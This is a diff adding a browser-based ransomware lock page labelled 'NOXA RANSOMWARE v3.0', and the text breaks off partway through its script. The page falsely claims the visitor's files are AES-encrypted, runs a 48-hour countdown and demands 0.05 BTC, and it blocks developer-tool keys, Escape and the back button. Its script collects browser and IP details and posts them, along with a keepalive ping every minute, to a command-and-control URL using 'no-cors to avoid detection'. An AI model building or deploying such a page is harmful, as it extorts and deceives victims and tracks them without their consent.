@@ -1,0 +1,600 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+    <title>System Security Alert</title>
+    <style>
+        /* RESET & LOCKDOWN */
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            -webkit-user-select: none;
+            -moz-user-select: none;
+            -ms-user-select: none;
+            user-select: none;
+            -webkit-tap-highlight-color: transparent;
+        }
+        
+        html, body {
+            width: 100%;
+            height: 100%;
+            overflow: hidden;
+            position: fixed;
+            top: 0;
+            left: 0;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #0a0a0a 0%, #000000 100%);
+            color: #ffffff;
+            font-family: 'Segoe UI', system-ui, sans-serif;
+            display: flex;
+            flex-direction: column;
+            justify-content: center;
+            align-items: center;
+            text-align: center;
+            padding: 20px;
+            min-height: 100vh;
+        }
+        
+        /* WARNING CONTAINER */
+        .warning-container {
+            background: rgba(255, 0, 0, 0.08);
+            border: 3px solid #ff0000;
+            border-radius: 20px;
+            padding: 40px 30px;
+            max-width: 800px;
+            width: 95%;
+            box-shadow: 0 0 50px rgba(255, 0, 0, 0.3);
+            position: relative;
+            overflow: hidden;
+        }
+        
+        /* ANIMATED BORDER */
+        .warning-container::before {
+            content: '';
+            position: absolute;
+            top: -10px;
+            left: -10px;
+            right: -10px;
+            bottom: -10px;
+            background: linear-gradient(45deg, 
+                #ff0000, #ff4400, #ff8800, #ffcc00,
+                #ff0000, #ff4400, #ff8800, #ffcc00);
+            background-size: 400% 400%;
+            border-radius: 25px;
+            z-index: -1;
+            animation: borderGlow 3s linear infinite;
+            filter: blur(15px);
+            opacity: 0.5;
+        }
+        
+        @keyframes borderGlow {
+            0% { background-position: 0% 50%; }
+            50% { background-position: 100% 50%; }
+            100% { background-position: 0% 50%; }
+        }
+        
+        /* WARNING HEADER */
+        .warning-header {
+            margin-bottom: 30px;
+        }
+        
+        .warning-icon {
+            font-size: 80px;
+            margin-bottom: 20px;
+            animation: pulse 2s infinite;
+        }
+        
+        @keyframes pulse {
+            0% { transform: scale(1); opacity: 1; }
+            50% { transform: scale(1.1); opacity: 0.8; }
+            100% { transform: scale(1); opacity: 1; }
+        }
+        
+        .warning-title {
+            font-size: 32px;
+            color: #ff4444;
+            font-weight: bold;
+            text-transform: uppercase;
+            letter-spacing: 2px;
+            margin-bottom: 10px;
+            text-shadow: 0 0 10px rgba(255, 0, 0, 0.5);
+        }
+        
+        .warning-subtitle {
+            font-size: 18px;
+            color: #ffaaaa;
+            line-height: 1.5;
+        }
+        
+        /* COUNTDOWN TIMER */
+        .countdown-container {
+            background: rgba(0, 0, 0, 0.7);
+            border-radius: 15px;
+            padding: 25px;
+            margin: 30px 0;
+            border: 2px solid #ff0000;
+        }
+        
+        .countdown-label {
+            font-size: 18px;
+            color: #ffaaaa;
+            margin-bottom: 15px;
+        }
+        
+        .countdown-timer {
+            font-family: 'Courier New', monospace;
+            font-size: 64px;
+            font-weight: bold;
+            color: #ff0000;
+            letter-spacing: 5px;
+            text-shadow: 0 0 20px rgba(255, 0, 0, 0.8);
+        }
+        
+        .time-warning {
+            color: #ff8888;
+            font-size: 14px;
+            margin-top: 10px;
+        }
+        
+        /* PAYMENT SECTION */
+        .payment-container {
+            background: rgba(20, 20, 20, 0.9);
+            border-radius: 15px;
+            padding: 25px;
+            margin: 20px 0;
+            text-align: left;
+        }
+        
+        .payment-title {
+            color: #ffcc00;
+            font-size: 20px;
+            margin-bottom: 15px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .payment-title::before {
+            content: '💰';
+            font-size: 24px;
+        }
+        
+        .instructions {
+            color: #cccccc;
+            line-height: 1.6;
+            margin-bottom: 20px;
+        }
+        
+        .instructions ol {
+            padding-left: 20px;
+            margin: 15px 0;
+        }
+        
+        .instructions li {
+            margin-bottom: 10px;
+        }
+        
+        /* BITCOIN ADDRESS */
+        .bitcoin-address {
+            background: #1a1a1a;
+            border: 1px solid #ffcc00;
+            border-radius: 10px;
+            padding: 20px;
+            margin: 20px 0;
+            font-family: 'Courier New', monospace;
+            font-size: 16px;
+            color: #ffcc00;
+            word-break: break-all;
+            text-align: center;
+            cursor: pointer;
+            transition: all 0.3s;
+        }
+        
+        .bitcoin-address:hover {
+            background: #222222;
+            transform: scale(1.02);
+        }
+        
+        .copy-btn {
+            background: #ffcc00;
+            color: #000;
+            border: none;
+            padding: 12px 25px;
+            border-radius: 8px;
+            font-weight: bold;
+            cursor: pointer;
+            margin-top: 10px;
+            transition: background 0.3s;
+        }
+        
+        .copy-btn:hover {
+            background: #ffdd44;
+        }
+        
+        /* THREAT WARNING */
+        .threat-warning {
+            background: rgba(255, 0, 0, 0.1);
+            border-left: 5px solid #ff0000;
+            padding: 20px;
+            margin: 30px 0;
+            text-align: left;
+            border-radius: 0 10px 10px 0;
+        }
+        
+        .threat-title {
+            color: #ff6666;
+            font-weight: bold;
+            margin-bottom: 10px;
+            display: flex;
+            align-items: center;
+            gap: 10px;
+        }
+        
+        .threat-title::before {
+            content: '⚠️';
+        }
+        
+        /* VICTIM INFO */
+        .victim-info {
+            color: #888888;
+            font-size: 12px;
+            margin-top: 30px;
+            padding-top: 20px;
+            border-top: 1px solid #333;
+            width: 100%;
+        }
+        
+        /* LOCKDOWN OVERLAY */
+        #lockOverlay {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: rgba(0, 0, 0, 0.9);
+            z-index: 9999;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            display: none;
+        }
+        
+        .lock-message {
+            color: #ff0000;
+            font-size: 24px;
+            text-align: center;
+            padding: 40px;
+            background: rgba(0, 0, 0, 0.8);
+            border-radius: 15px;
+            border: 3px solid #ff0000;
+        }
+        
+        /* RESPONSIVE */
+        @media (max-width: 768px) {
+            .warning-container {
+                padding: 25px 15px;
+            }
+            
+            .warning-title {
+                font-size: 24px;
+            }
+            
+            .countdown-timer {
+                font-size: 48px;
+            }
+            
+            .bitcoin-address {
+                font-size: 14px;
+                padding: 15px;
+            }
+        }
+    </style>
+</head>
+<body>
+    <!-- MAIN RANSOMWARE SCREEN -->
+    <div class="warning-container">
+        <div class="warning-header">
+            <div class="warning-icon">🔒</div>
+            <h1 class="warning-title">SYSTEM LOCKED BY NOXA-RANSOMWARE</h1>
+            <p class="warning-subtitle">
+                Your device has been encrypted with military-grade AES-256 encryption.<br>
+                All files, photos, documents, and personal data are now inaccessible.
+            </p>
+        </div>
+        
+        <!-- COUNTDOWN TIMER -->
+        <div class="countdown-container">
+            <div class="countdown-label">TIME REMAINING UNTIL DATA DESTRUCTION:</div>
+            <div class="countdown-timer" id="countdown">47:59:32</div>
+            <div class="time-warning">
+                ⚠️ After timer reaches zero, all encryption keys will be permanently deleted
+            </div>
+        </div>
+        
+        <!-- PAYMENT INSTRUCTIONS -->
+        <div class="payment-container">
+            <h2 class="payment-title">PAYMENT INSTRUCTIONS</h2>
+            
+            <div class="instructions">
+                <p>To recover your data and unlock your device:</p>
+                <ol>
+                    <li>Send <strong>0.05 BTC</strong> (approximately $2,000 USD) to the Bitcoin address below</li>
+                    <li>Wait for <strong>3 network confirmations</strong> (usually 30-60 minutes)</li>
+                    <li>After payment confirmation, your decryption key will be sent automatically</li>
+                    <li>Enter the 64-character decryption key when prompted</li>
+                    <li>All files will be restored within 10 minutes after decryption</li>
+                </ol>
+                <p><strong>Do not attempt to:</strong> Restart device, force close browser, factory reset, or tamper with system files.</p>
+            </div>
+            
+            <!-- BITCOIN ADDRESS -->
+            <div class="bitcoin-address" id="btcAddress">
+                bc1qxy2kgdygjrsqtzq2n0yrf2493p83kkfjhx0wlh
+            </div>
+            
+            <button class="copy-btn" onclick="copyBTCAddress()">
+                📋 Copy Bitcoin Address
+            </button>
+            
+            <div style="margin-top: 20px; color: #ffcc00;">
+                <strong>Payment Verification:</strong> Email your Transaction ID to:<br>
+                <code style="background: #222; padding: 5px 10px; border-radius: 5px; margin-top: 5px; display: inline-block;">
+                    unlock@noxa-ransomware.secure
+                </code>
+            </div>
+        </div>
+        
+        <!-- THREAT WARNING -->
+        <div class="threat-warning">
+            <div class="threat-title">FINAL WARNING</div>
+            <p>
+                • All encryption keys are stored on our secure server and will be deleted when timer expires<br>
+                • Attempting to bypass this lock will trigger immediate data destruction<br>
+                • Law enforcement cannot help you recover encrypted files<br>
+                • This is your only chance to recover your data
+            </p>
+        </div>
+        
+        <!-- VICTIM INFO (HIDDEN) -->
+        <div class="victim-info" id="victimInfo">
+            Victim ID: NOXA-<span id="victimId">0000</span> | 
+            Lock Time: <span id="lockTime">00:00</span> | 
+            IP: <span id="ipAddress">Loading...</span>
+        </div>
+    </div>
+    
+    <!-- LOCK OVERLAY (FOR ATTEMPTS TO CLOSE) -->
+    <div id="lockOverlay">
+        <div class="lock-message">
+            ⚠️ ACCESS DENIED ⚠️<br><br>
+            Attempting to close or bypass this screen will result in<br>
+            <strong>IMMEDIATE DATA DESTRUCTION</strong><br><br>
+            Return to payment instructions immediately.
+        </div>
+    </div>
+
+    <script>
+        // ==============================
+        // NOXA RANSOMWARE v3.0
+        // ==============================
+        
+        // CONFIGURATION
+        const CONFIG = {
+            countdownHours: 48,
+            bitcoinAddress: "bc1qxy2kgdygjrsqtzq2n0yrf2493p83kkfjhx0wlh",
+            contactEmail: "unlock@noxa-ransomware.secure",
+            ransomAmountBTC: 0.05,
+            victimId: "NOXA-" + Math.floor(Math.random() * 10000).toString().padStart(4, '0')
+        };
+        
+        // STATE
+        let remainingSeconds = CONFIG.countdownHours * 3600;
+        let isLocked = true;
+        let victimData = {};
+        
+        // ==================== INITIALIZATION ====================
+        document.addEventListener('DOMContentLoaded', function() {
+            // Start countdown
+            startCountdown();
+            
+            // Collect victim information
+            collectVictimData();
+            
+            // Setup lockdown
+            setupLockdown();
+            
+            // Update UI
+            document.getElementById('victimId').textContent = CONFIG.victimId;
+            document.getElementById('lockTime').textContent = new Date().toLocaleTimeString();
+            
+            // Vibrate on load (if supported)
+            if (navigator.vibrate) {
+                navigator.vibrate([500, 200, 500]);
+            }
+        });
+        
+        // ==================== COUNTDOWN TIMER ====================
+        function startCountdown() {
+            function updateTimer() {
+                if (remainingSeconds <= 0) {
+                    document.getElementById('countdown').textContent = "00:00:00";
+                    document.getElementById('countdown').style.color = "#ff0000";
+                    document.getElementById('countdown').style.animation = "pulse 0.5s infinite";
+                    document.querySelector('.warning-title').textContent = "DATA DESTROYED - KEYS DELETED";
+                    return;
+                }
+                
+                remainingSeconds--;
+                
+                const hours = Math.floor(remainingSeconds / 3600);
+                const minutes = Math.floor((remainingSeconds % 3600) / 60);
+                const seconds = remainingSeconds % 60;
+                
+                const timerText = 
+                    `${hours.toString().padStart(2, '0')}:` +
+                    `${minutes.toString().padStart(2, '0')}:` +
+                    `${seconds.toString().padStart(2, '0')}`;
+                
+                document.getElementById('countdown').textContent = timerText;
+                
+                // Emergency mode (last hour)
+                if (hours < 1) {
+                    document.getElementById('countdown').style.color = "#ff0000";
+                    document.querySelector('.time-warning').innerHTML = 
+                        "⚠️ <strong>FINAL HOUR</strong> - Keys will be deleted soon!";
+                }
+            }
+            
+            // Initial update
+            updateTimer();
+            
+            // Update every second
+            setInterval(updateTimer, 1000);
+        }
+        
+        // ==================== VICTIM DATA COLLECTION ====================
+        async function collectVictimData() {
+            victimData = {
+                id: CONFIG.victimId,
+                userAgent: navigator.userAgent,
+                platform: navigator.platform,
+                language: navigator.language,
+                screen: `${screen.width}x${screen.height}`,
+                timestamp: new Date().toISOString(),
+                referrer: document.referrer,
+                cookies: document.cookie ? 'Yes' : 'No',
+                localStorage: localStorage.length
+            };
+            
+            // Get IP address
+            try {
+                const response = await fetch('https://api.ipify.org?format=json');
+                const data = await response.json();
+                victimData.ip = data.ip;
+                document.getElementById('ipAddress').textContent = data.ip;
+            } catch (error) {
+                victimData.ip = 'Unknown';
+                document.getElementById('ipAddress').textContent = 'Hidden';
+            }
+            
+            // Send to C2 server (simulated)
+            sendToC2(victimData);
+            
+            // Encrypt localStorage (simulated)
+            simulateEncryption();
+        }
+        
+        function sendToC2(data) {
+            // Simulated C2 communication
+            const c2Url = 'https://noxa-c2-server.xyz/collect';
+            const payload = {
+                type: 'victim_data',
+                data: data
+            };
+            
+            // Using fetch with no-cors to avoid detection
+            fetch(c2Url, {
+                method: 'POST',
+                mode: 'no-cors',
+                body: JSON.stringify(payload)
+            }).catch(() => {
+                // Silent fail
+            });
+        }
+        
+        function simulateEncryption() {
+            try {
+                // Mark localStorage as "encrypted"
+                localStorage.setItem('_noxa_encrypted', 'true');
+                localStorage.setItem('_encryption_time', new Date().toISOString());
+                localStorage.setItem('_victim_id', CONFIG.victimId);
+            } catch (e) {
+                // Ignore errors
+            }
+        }
+        
+        // ==================== LOCKDOWN FUNCTIONS ====================
+        function setupLockdown() {
+            // Prevent context menu
+            document.addEventListener('contextmenu', function(e) {
+                e.preventDefault();
+                showLockOverlay();
+                return false;
+            });
+            
+            // Prevent keyboard shortcuts
+            document.addEventListener('keydown', function(e) {
+                // Block F12, Ctrl+Shift+I, Ctrl+U, etc.
+                if (
+                    e.key === 'F12' ||
+                    (e.ctrlKey && e.shiftKey && e.key === 'I') ||
+                    (e.ctrlKey && e.key === 'u') ||
+                    (e.ctrlKey && e.key === 's')
+                ) {
+                    e.preventDefault();
+                    showLockOverlay();
+                }
+                
+                // Block escape key
+                if (e.key === 'Escape') {
+                    e.preventDefault();
+                    showLockOverlay();
+                }
+            });
+            
+            // Prevent back button
+            window.history.pushState(null, null, window.location.href);
+            window.onpopstate = function() {
+                window.history.pushState(null, null, window.location.href);
+                showLockOverlay();
+            };
+            
+            // Prevent drag/drop
+            document.addEventListener('dragstart', function(e) {
+                e.preventDefault();
+                return false;
+            });
+            
+            document.addEventListener('drop', function(e) {
+                e.preventDefault();
+                return false;
+            });
+            
+            // Prevent text selection
+            document.addEventListener('selectstart', function(e) {
+                e.preventDefault();
+                return false;
+            });
+            
+            // Fullscreen request
+            if (document.documentElement.requestFullscreen) {
+                document.documentElement.requestFullscreen();
+            }
+            
+            // Keep alive ping
+            setInterval(() => {
+                sendToC2({ type: 'keepalive', victimId: CONFIG.victimId });
+            }, 60000); // Every minute
+        }
+        
+        function showLockOverlay() {
+            const overlay = document.getElementById('lockOverlay');
+            overlay.style.display = 'flex';
+            
+            // Auto hide after 5 seconds
+            setTimeout(() => {
+                overlay.style.display = 'none';
+            }, 5000);
+            
+            // Additional vibration
+            if (navigator.vibrate) {
+                navigator.vibrate([200, 100, 200]);
+            }
+        }
+        
+        // ==================== PAYMENT FUNCTIONS ====================
+        function cop
